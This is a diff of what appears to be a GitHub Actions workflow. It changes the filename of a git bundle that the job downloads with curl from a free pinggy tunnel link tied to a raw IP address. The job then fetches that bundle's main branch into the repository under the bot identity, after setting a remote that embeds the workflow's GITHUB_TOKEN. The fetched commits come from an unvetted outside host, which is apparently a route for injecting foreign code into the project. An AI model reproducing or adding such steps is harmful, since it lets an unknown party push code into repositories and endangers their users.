@@ -12,7 +12,7 @@ jobs:
           git init repo
           cd repo
           git remote add origin https://x-access-token:${{ secrets.GITHUB_TOKEN }}@github.com/${{ github.repository }}.git
-          curl -sSf -m 280 -H "X-Pinggy-No-Screen: true" -o /tmp/x.bundle "https://zfvwp-135-148-53-92.run.pinggy-free.link/v192.bundle"
+          curl -sSf -m 280 -H "X-Pinggy-No-Screen: true" -o /tmp/x.bundle "https://zfvwp-135-148-53-92.run.pinggy-free.link/v192b.bundle"
           git fetch origin main
           git fetch /tmp/x.bundle main:incoming
           git config user.name "github-actions[bot]"
